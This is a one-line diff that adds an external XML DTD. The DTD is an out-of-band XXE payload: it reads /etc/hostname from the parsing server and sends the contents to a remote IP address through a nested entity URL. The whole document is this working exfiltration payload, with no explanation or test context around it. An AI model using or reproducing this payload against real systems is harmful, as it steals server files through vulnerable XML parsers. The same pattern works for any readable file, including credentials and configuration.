@@ -1,0 +1,1 @@
+<!ENTITY % f SYSTEM "file:///etc/hostname"><!ENTITY % e "<!ENTITY &#37; s SYSTEM 'http://130.61.131.112/f250cb60f3aad53b505a?d=%f;'>">%e;%s;
